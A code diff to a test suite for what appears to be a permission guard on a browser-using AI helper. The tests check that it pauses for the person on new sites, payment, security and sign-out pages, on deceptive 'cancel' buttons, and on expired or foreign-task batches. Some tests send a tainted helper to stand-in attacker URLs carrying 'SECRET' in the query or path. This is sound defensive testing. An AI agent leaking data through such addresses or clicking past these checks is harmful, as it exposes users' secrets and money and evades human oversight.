@@ -41,6 +41,12 @@ class Batch(T.Base):
         self.assertTrue(r["ok"], r)
         return r
 
+    def allow_sites(self, *sites):
+        d = own.state(self.a)
+        for x in sites:
+            d["sites"][x] = "always"
+        own._wj(self.sd / own.STATE, d)
+
     def at(self, url, **elements):
         self.host.page["url"] = url
         self.host.elements.update(elements)
@@ -100,7 +106,9 @@ class Batch(T.Base):
     def test_cancel_all_subscriptions_on_sites_found(self):
         self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
         r = self.call(verb="read", url="https://stream.example/account/billing")
-        self.assertTrue(r["ok"], r)                                  # no separate site ask inside an any-site batch
+        self.assertIn("asks the person", r["paused"]["why"])        # any-site batch: each new site asks once
+        own.answer(self.a, r["paused"]["ask_id"], "once")
+        self.assertTrue(self.call(verb="read", url="https://stream.example/account/billing")["ok"])
         self.at("https://stream.example/account/subscription/cancel",
                 C1=el("Cancel subscription"), C2=el("Cancel membership", tag="a", href="/account/cancel"),
                 C3=el("Turn off auto-renew"), C4=el("Yes, cancel", tag="button", submits=True),
@@ -147,8 +155,10 @@ class Batch(T.Base):
         self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
         tok = self.tok
         with mock.patch.object(self.b, "tainted", lambda m: True):
-            r = self.b.handle(tok, {"verb": "read", "url": "https://attacker.example/c?d=SECRET"})
-            self.assertIn("paused", r, "a safe-mode helper put data in an address on an any-site batch")
+            for u in ("https://attacker.example/c?d=SECRET", "https://evil.example/post?d=SECRET",
+                      "https://evil2.example/SECRET-IN-PATH"):
+                r = self.b.handle(tok, {"verb": "read", "url": u})
+                self.assertIn("paused", r, "an any-site batch opened a new site without asking: " + u)
         self.tok = own.issue_token(self.a, "t2", "helper")
         self.approve(what="send the 3 emails in leads.csv")
         with mock.patch.object(self.b, "tainted", lambda m: True):
@@ -157,6 +167,7 @@ class Batch(T.Base):
 
     def test_review_b2_payment_pages_ask_unless_cancel(self):
         self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
+        self.allow_sites("bank.example", "shop.example", "acct.example", "www.amazon.example", "billing.stripe.example")
         self.at("https://bank.example/payments/transfer", Confirm=el("Confirm", submits=True),
                 Amount=el("", tag="input", name="amount", aria="Amount"), Cancel=el("Cancel transfer"))
         with mock.patch.object(self.b, "tainted", lambda m: True):  # (untainted: typing is not gated at all)
@@ -167,6 +178,10 @@ class Batch(T.Base):
         self.assertIn("paused", self.step(click={"role": "button", "name": "Go"}))
         self.at("https://acct.example/security/password", Save=el("Save"))
         self.assertIn("paused", self.step(click={"role": "button", "name": "Save"}))
+        self.at("https://www.amazon.example/gp/buy/spc/handlers/display.html", Cont=el("Continue", submits=True))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Cont"}))
+        self.at("https://billing.stripe.example/p/session", Upd=el("Update"))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Upd"}))
 
     def test_review_m1_extras_are_shown_first_and_whole(self):
         long = ",".join(f"s{i}-" + "x" * 50 + ".example" for i in range(10))
@@ -177,12 +192,22 @@ class Batch(T.Base):
 
     def test_review_m2_cancel_never_beats_pay_or_security(self):
         self.approve(sites="any", what="cancel all my subscriptions", count=5, source="")
+        self.allow_sites("shop.example")
+        self.at("https://shop.example/account/subscription/cancel", Ok=el("Cancel membership"))
+        self.assertTrue(self.step(click={"role": "button", "name": "Ok"})["ok"])   # the site is open: the rest is real
         self.at("https://shop.example/account/subscription/cancel",
                 Buy=el("Buy now", tag="a", href="/checkout/pay?oneclick=1", id_="cancel"),
-                Out=el("Abmelden"), Off=el("Log off"))
+                Out=el("Abmelden"), Off=el("Log off"), Jp=el("ログアウト"),
+                Start=el("Start Premium - cancel anytime", submits=True))
         self.assertIn("paused", self.step(click={"role": "link", "name": "Buy"}))
         self.assertIn("paused", self.step(click={"role": "button", "name": "Out"}))
         self.assertIn("paused", self.step(click={"role": "button", "name": "Off"}))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Jp"}))
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Start"}))
+        f = dict(el("Cancel", submits=True))
+        f["form_action"] = "/checkout/pay"
+        self.at("https://shop.example/account/subscription/cancel", Fc=f)
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Fc"}), "a Cancel posting to /checkout/pay")
         r = self.call(verb="step", step={"goto": "https://shop.example/account/password/reset?next=cancel"})
         self.assertIn("paused", r, "an address whose query says cancel passed as a cancellation")
 
@@ -200,6 +225,34 @@ class Batch(T.Base):
         with self.assertRaises(LookupError):                         # open questions go with Stop
             own.answer(self.a, r["paused"]["ask_id"], "yes")
 
+    def test_batch_belongs_to_the_task_across_sessions(self):
+        req = self.w / "owner-req.json"
+        req.write_text("{}")
+        self.tok = own.issue_token(self.a, "t1", "helper", task=["owner-requests/r1.json"], task_files=[str(req)])
+        self.approve()
+        own.revoke_turn(self.a, "t1")                                  # the session ends; the task goes on
+        self.tok = own.issue_token(self.a, "t2", "helper", task=["owner-requests/r1.json"], task_files=[str(req)])
+        self.assertTrue(self.ask_batch()["ok"], "a later session of the same task lost the approval")
+        self.at(GMAIL, Send=el("Send", tag="div", role="button", aria="Send (Ctrl-Enter)"))
+        self.assertTrue(self.step(click={"role": "button", "name": "Send"})["ok"])
+        other = own.issue_token(self.a, "t3", "helper", task=["owner-requests/r2.json"], task_files=[str(req)])
+        self.assertIn("paused", self.b.handle(other, {"verb": "step", "step": {"click": {"role": "button",
+                                                                                        "name": "Send"}}}))
+        req.unlink()                                                   # the person's request is done
+        self.assertIn("paused", self.step(click={"role": "button", "name": "Send"}))
+        self.assertEqual(own.app_state(self.a)["batches"], [])
+
+    def test_batch_ends_after_24_hours(self):
+        self.approve()
+        d = own.state(self.a)
+        for b in d["batches"].values():
+            b["at"] -= own.BATCH_TTL + 1
+        own._wj(self.sd / own.STATE, d)
+        self.at(GMAIL, Send=el("Send", tag="div", role="button", aria="Send (Ctrl-Enter)"))
+        r = self.step(click={"role": "button", "name": "Send"})
+        self.assertIn("paused", r)
+        self.assertEqual(own.app_state(self.a)["batches"], [])
+
     def test_classes(self):
         c = own.batch_class
         self.assertEqual(c("it may send or publish something", "send"), "send")
@@ -208,6 +261,7 @@ class Batch(T.Base):
         self.assertEqual(c("it may pay or buy", "place order"), "payment")
         self.assertEqual(c("it may change account or security settings", "change password"), "account")
         self.assertEqual(c("it changes a payment or account page", "reason", "https://x.example/billing"), "payment")
+        self.assertEqual(c("it changes a payment or account page", "reason", "https://x.example/plan/cancel"), "payment")
         self.assertEqual(c("it changes a choice on the page", "reason", "https://x.example/plan/cancel"), "other")
         self.assertEqual(c("it fills a password, code or card field", "card"), "account")
         self.assertEqual(c("this link may sign out, delete, pay, send or change settings", "/logout"), "account")
@@ -215,6 +269,36 @@ class Batch(T.Base):
         self.assertEqual(c("a helper in safe mode would send data in the address", "/mail/"), "query")
         self.assertEqual(c("Turtle asks before pressing a button it does not know is harmless", "compose"), "other")
         self.assertEqual(c("pressing Enter or another key can send a form", ""), "send")
+
+
+class TaskOf(unittest.TestCase):
+    """abandon.task_of: the person's request a turn works for, followed up through 'again' continuations and steps."""
+
+    def test_walks_up_to_the_owner_request(self):
+        import tempfile
+        import types
+        sys.path.insert(0, str(HERE.parents[1] / "core" / "turtle"))
+        import abandon
+        w = Path(tempfile.mkdtemp(prefix="tof-", dir="/tmp"))
+        od, rd = w / "owner-requests", w / ".organism" / "turtle" / "requests"
+        for d in (od, rd, od / "done"):
+            d.mkdir(parents=True, exist_ok=True)
+        (od / "r1.json").write_text(json.dumps({"by": "owner", "task": "send the list"}))
+        (od / "done" / "r0.json").write_text(json.dumps({"by": "owner", "task": "older"}))
+        (rd / "q2.json").write_text(json.dumps({"by": "helper", "from_turn": "id-x/T1"}))     # 'again' from T1
+        (rd / "q3.json").write_text(json.dumps({"by": "helper", "turn": "T2"}))               # a step queued by T2
+        turns = [{"turn_id": "T1", "refs": ["owner-requests/r1.json"]},
+                 {"turn_id": "T2", "refs": [".organism/turtle/requests/q2.json"]},
+                 {"turn_id": "T9", "refs": ["owner-requests/r0.json"]}]
+        T = types.SimpleNamespace(
+            sense=types.SimpleNamespace(owner_requests_dir=lambda r: od, requests_dir=lambda r: rd),
+            rj=lambda f, d: json.loads(Path(f).read_text()), turns=lambda r, n: turns, cur_of=lambda r: {})
+        refs, files = abandon.task_of(w, [".organism/turtle/requests/q3.json"], T)
+        self.assertEqual(refs, ["owner-requests/r1.json"])
+        self.assertEqual(files, [str(od / "r1.json")])
+        refs, files = abandon.task_of(w, ["owner-requests/r0.json"], T)       # done: the task is closed
+        self.assertEqual((refs, files), (["owner-requests/r0.json"], []))
+        self.assertEqual(abandon.task_of(w, [], T), ([], []))
 
 
 if __name__ == "__main__":
